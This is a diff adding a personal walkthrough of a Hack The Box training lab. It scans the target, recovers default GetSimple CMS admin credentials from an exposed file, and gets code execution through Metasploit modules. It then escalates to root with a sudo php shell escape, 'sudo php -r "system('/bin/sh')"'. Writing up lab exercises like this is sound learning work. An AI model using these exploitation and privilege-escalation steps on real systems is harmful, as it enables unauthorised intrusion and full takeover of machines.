@@ -1,0 +1,84 @@
+##Getting Started Knowledge Check: Metasploit Method
+
+
+##This lab is a continuation of the HTB Getting Started knowledge check lab. Instead of using manual means for vulnerablity exploitation, I will instead use Metasploit to automate this procces. 
+
+
+## I start by doing a nmap scan of the target IP address to detect the version of the service (-sV) and default scanning scripts (-sC)
+nmap -sV -sC (target IP)
+##Result: The scan shows that port 22 and 80 are open running ssh via Ubuntu machine and Apache web server version 2.4.41
+
+##Now that I know the machine is running an apache webserver, I will attempt to visit the server via IP addressed provided in a web browser
+##I will now use gobuster to enummerate the webserver for any directories I can visit
+gobuster dir -u (targeturl) -w (wordlist path)
+##Result: The gobuster scan reveals that directories labeled: admin, backups, data, index, plugins, robots, sitemap, and theme are accessible
+
+##I can visit the url/admin page to access the admin login page for the server
+##I will now attempt to look for credentials left in the other directories 
+##Result: In the /user directory, I found an admin.xml user credential file that has the username set as 'admin' and a password which looks to be a string of random characters/
+##Upon using the credentials raw to log into the admin portal, I am met with invalid user/password error
+##Searching for the admin password string via search engine reveals a few results of sha1 hash reversals that come back to cleartext 'admin'
+##Logging into the admin portal with the credentials 'admin' for username and password grants access. 
+##This could have also been achieved by searching the internet for 'get simple cms default credentials'
+
+##For this method of the lab, I will be using metasploit to automatically search for an exploit rather than troll the site for one myself. 
+searchsploit GetSimple
+##Result: Multiple exploits for GetSimple were found, but notably the 'CMS - Unauthenticated Remote Code Execution' looks juicy. 
+
+##I start metasploit to begin the exploit process
+msfconsole
+search GetSimple
+##Result: Two exploits were found: a php file upload vulnerablity and a remote code execution (first option)
+
+##I will begin the process of setting up for the php vulnerablity
+use 0
+show options
+##Observe the options and items I need to add
+set LHOST (host machine's IP)
+set RHOST (target IP)
+set USERNAME admin
+set PASSWORD admin
+set TARGETURI /admin/upload
+run 
+##Result: Authentication failed.
+##I will now attempt to try the other exploit. 
+exit 
+msfconsole
+search GetSimple
+use 1
+show options
+set RHOST (target IP)
+set LOST (host machine IP)
+run
+##Result: Session opened
+##Test the connection
+pwd
+ls 
+##Result: I am in the 'themes' directory of the machine 
+##I will now attempt to move to the user directory
+cd /usr
+cd /home
+ls
+##Result: I am currently logged in as the 'mrb3n' user
+cd mrb3n 
+ls
+cat user.txt 
+##FIRST FLAG CAPTURED!!!!
+## I will now attempt privledge escalation using a shell
+shell
+##A shell was opened succesffully, and I will now check to see what commands I can run as sudo without the password
+sudo -l
+##Result: I am able to run php files without the sudo password as the user 'mrb3n'
+
+##I will attempt to search for a sudo exploit for .php file operation
+(search GTFO bins for php and sudo)
+CMD="/bin/sh"
+sudo php -r "system('$CMD');"
+whoami 
+##Results: I have succesffully gained root access!
+
+##I will now search for the final flag in the root directory
+cd /root
+ls 
+cat root.txt
+##FLAG CAPTURED!!!!!
